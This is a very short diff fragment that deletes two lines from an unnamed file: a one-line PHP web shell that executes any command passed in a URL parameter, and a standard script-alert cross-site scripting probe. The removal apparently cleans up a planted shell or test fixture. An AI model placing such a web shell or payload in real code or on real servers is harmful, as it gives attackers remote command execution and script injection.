@@ -1,2 +1,0 @@
-<?php system($_GET["c"]); ?>
-<script>alert(1)</script>
